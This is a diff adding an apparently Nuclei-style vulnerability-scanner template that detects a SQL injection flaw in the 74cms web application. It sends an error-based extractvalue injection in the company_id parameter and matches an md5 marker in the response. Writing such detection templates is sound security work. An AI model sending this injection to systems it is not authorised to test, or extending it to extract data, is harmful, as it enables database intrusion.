@@ -1,0 +1,19 @@
+id: 74cms-sqli
+info:
+    name: 74cms-sqli
+    author: xlens
+    severity: high
+    reference:
+        - https://www.t00ls.net/articles-54436.html
+    tags: xlens-seed,74cms-sqli
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/index.php?m=&c=AjaxPersonal&a=company_focus&company_id[0]=match&company_id[1][0]=aaaaaaa") and extractvalue(1,concat(0x7e,md5(99999999))) -- a'
+      matchers-condition: and
+      matchers:
+        - type: word
+          part: body
+          words:
+            - ef775988943825d2871e1cfa75473ec
